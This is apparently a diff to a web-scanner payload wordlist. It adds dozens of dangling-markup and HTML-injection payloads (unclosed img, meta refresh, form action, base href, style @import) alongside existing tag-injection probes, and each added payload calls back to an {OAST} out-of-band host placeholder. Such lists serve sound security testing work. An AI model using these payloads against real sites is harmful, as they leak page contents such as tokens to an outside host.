@@ -1,3 +1,13 @@
+"><img src='//{OAST}/?
+"><meta http-equiv="refresh" content='4; URL=//{OAST}/?
+"><select><option>
+'"><!--
+'><img src="//{OAST}/?
+--><!--
+<!--
+<![CDATA[
+<a href="//{OAST}/?
+<a href='//{OAST}/?
 <a/> TAG INJECTED BEFORE<br>
 <a2/> TAG INJECTED BEFORE<br>
 <abbr/> TAG INJECTED BEFORE<br>
@@ -10,9 +20,13 @@
 <area/> TAG INJECTED BEFORE<br>
 <article/> TAG INJECTED BEFORE<br>
 <aside/> TAG INJECTED BEFORE<br>
+<audio src='//{OAST}/?
 <audio/> TAG INJECTED BEFORE<br>
 <audio2/> TAG INJECTED BEFORE<br>
 <b/> TAG INJECTED BEFORE<br>
+<base href='//{OAST}/
+<base href='//{OAST}/'><a href=x>
+<base target='
 <base/> TAG INJECTED BEFORE<br>
 <basefont/> TAG INJECTED BEFORE<br>
 <bdi/> TAG INJECTED BEFORE<br>
@@ -21,8 +35,11 @@
 <big/> TAG INJECTED BEFORE<br>
 <blink/> TAG INJECTED BEFORE<br>
 <blockquote/> TAG INJECTED BEFORE<br>
+<body background='//{OAST}/?
 <body/> TAG INJECTED BEFORE<br>
 <br/> TAG INJECTED BEFORE<br>
+<button form=x formaction='//{OAST}/'>
+<button name=x type=submit formaction='//{OAST}/'><textarea name=y>
 <button/> TAG INJECTED BEFORE<br>
 <canvas/> TAG INJECTED BEFORE<br>
 <caption/> TAG INJECTED BEFORE<br>
@@ -42,18 +59,24 @@
 <dfn/> TAG INJECTED BEFORE<br>
 <dialog/> TAG INJECTED BEFORE<br>
 <dir/> TAG INJECTED BEFORE<br>
+<div style="background:url('//{OAST}/?
 <div/> TAG INJECTED BEFORE<br>
 <dl/> TAG INJECTED BEFORE<br>
 <dt/> TAG INJECTED BEFORE<br>
 <element/> TAG INJECTED BEFORE<br>
 <em/> TAG INJECTED BEFORE<br>
+<embed src='//{OAST}/?
 <embed/> TAG INJECTED BEFORE<br>
 <fieldset/> TAG INJECTED BEFORE<br>
 <figcaption/> TAG INJECTED BEFORE<br>
 <figure/> TAG INJECTED BEFORE<br>
 <font/> TAG INJECTED BEFORE<br>
 <footer/> TAG INJECTED BEFORE<br>
+<form action='//{OAST}/' method=post><input type=submit value=Continue><textarea name=x>
+<form action='//{OAST}/'><select name=x><option>
+<form action='//{OAST}/'><textarea name=x>
 <form/> TAG INJECTED BEFORE<br>
+<form><button formaction=//{OAST}/>X</button>
 <frame/> TAG INJECTED BEFORE<br>
 <frameset/> TAG INJECTED BEFORE<br>
 <h1/> TAG INJECTED BEFORE<br>
@@ -63,13 +86,23 @@
 <hr/> TAG INJECTED BEFORE<br>
 <html/> TAG INJECTED BEFORE<br>
 <i/> TAG INJECTED BEFORE<br>
+<iframe name='
+<iframe src='//{OAST}/?
 <iframe/> TAG INJECTED BEFORE<br>
 <iframe2/> TAG INJECTED BEFORE<br>
+<image src='//{OAST}/?
 <image/> TAG INJECTED BEFORE<br>
 <image2/> TAG INJECTED BEFORE<br>
 <image3/> TAG INJECTED BEFORE<br>
+<img src="//{OAST}/?
+<img src='https://{OAST}/?
+<img src=//{OAST}/?
+<img src=`//{OAST}/?
+<img srcset='//{OAST}/?
 <img/> TAG INJECTED BEFORE<br>
+<img/src='//{OAST}/?
 <img2/> TAG INJECTED BEFORE<br>
+<input type=image src='//{OAST}/?
 <input/> TAG INJECTED BEFORE<br>
 <input2/> TAG INJECTED BEFORE<br>
 <input3/> TAG INJECTED BEFORE<br>
@@ -81,14 +114,21 @@
 <label/> TAG INJECTED BEFORE<br>
 <legend/> TAG INJECTED BEFORE<br>
 <li/> TAG INJECTED BEFORE<br>
+<link rel=prefetch href='//{OAST}/?
+<link rel=preload as=image href='//{OAST}/?
+<link rel=stylesheet href='//{OAST}/?
 <link/> TAG INJECTED BEFORE<br>
 <listing/> TAG INJECTED BEFORE<br>
 <main/> TAG INJECTED BEFORE<br>
 <map/> TAG INJECTED BEFORE<br>
 <mark/> TAG INJECTED BEFORE<br>
 <marquee/> TAG INJECTED BEFORE<br>
+<math><a xlink:href='//{OAST}/?
 <menu/> TAG INJECTED BEFORE<br>
 <menuitem/> TAG INJECTED BEFORE<br>
+<meta http-equiv="refresh" content="0;URL=https://{OAST}/?
+<meta http-equiv="refresh" content='0;URL=https://{OAST}/?
+<meta name=referrer content=unsafe-url><img src='//{OAST}/?
 <meta/> TAG INJECTED BEFORE<br>
 <meter/> TAG INJECTED BEFORE<br>
 <multicol/> TAG INJECTED BEFORE<br>
@@ -96,17 +136,23 @@
 <nextid/> TAG INJECTED BEFORE<br>
 <nobr/> TAG INJECTED BEFORE<br>
 <noembed/> TAG INJECTED BEFORE<br>
+<noembed><p title="
 <noframes/> TAG INJECTED BEFORE<br>
 <noscript/> TAG INJECTED BEFORE<br>
+<noscript><p title="
+<object data='//{OAST}/?
 <object/> TAG INJECTED BEFORE<br>
 <ol/> TAG INJECTED BEFORE<br>
 <optgroup/> TAG INJECTED BEFORE<br>
 <option/> TAG INJECTED BEFORE<br>
+<option>
 <output/> TAG INJECTED BEFORE<br>
 <p/> TAG INJECTED BEFORE<br>
 <param/> TAG INJECTED BEFORE<br>
 <picture/> TAG INJECTED BEFORE<br>
 <plaintext/> TAG INJECTED BEFORE<br>
+<plaintext>
+<portal src='//{OAST}/?
 <pre/> TAG INJECTED BEFORE<br>
 <progress/> TAG INJECTED BEFORE<br>
 <q/> TAG INJECTED BEFORE<br>
@@ -120,25 +166,34 @@
 <script/> TAG INJECTED BEFORE<br>
 <section/> TAG INJECTED BEFORE<br>
 <select/> TAG INJECTED BEFORE<br>
+<select><option>
 <set/> TAG INJECTED BEFORE<br>
 <shadow/> TAG INJECTED BEFORE<br>
 <slot/> TAG INJECTED BEFORE<br>
 <small/> TAG INJECTED BEFORE<br>
+<source srcset='//{OAST}/?
 <source/> TAG INJECTED BEFORE<br>
 <spacer/> TAG INJECTED BEFORE<br>
 <span/> TAG INJECTED BEFORE<br>
 <strike/> TAG INJECTED BEFORE<br>
 <strong/> TAG INJECTED BEFORE<br>
 <style/> TAG INJECTED BEFORE<br>
+<style>@import '//{OAST}/?
+<style>@import url('//{OAST}/?
+<style>body{background:url('//{OAST}/?
 <sub/> TAG INJECTED BEFORE<br>
 <summary/> TAG INJECTED BEFORE<br>
 <sup/> TAG INJECTED BEFORE<br>
 <svg/> TAG INJECTED BEFORE<br>
+<svg><image href='//{OAST}/?
+<table background='//{OAST}/?
 <table/> TAG INJECTED BEFORE<br>
 <tbody/> TAG INJECTED BEFORE<br>
 <td/> TAG INJECTED BEFORE<br>
 <template/> TAG INJECTED BEFORE<br>
+<textarea name=x form=f>
 <textarea/> TAG INJECTED BEFORE<br>
+<textarea>
 <tfoot/> TAG INJECTED BEFORE<br>
 <th/> TAG INJECTED BEFORE<br>
 <thead/> TAG INJECTED BEFORE<br>
@@ -150,7 +205,9 @@
 <u/> TAG INJECTED BEFORE<br>
 <ul/> TAG INJECTED BEFORE<br>
 <var/> TAG INJECTED BEFORE<br>
+<video poster='//{OAST}/?
 <video/> TAG INJECTED BEFORE<br>
 <video2/> TAG INJECTED BEFORE<br>
 <wbr/> TAG INJECTED BEFORE<br>
-<xmp/> TAG INJECTED BEFORE<br>
+<xmp/> TAG INJECTED BEFORE<br><img src='//{OAST}/?
+<xmp>
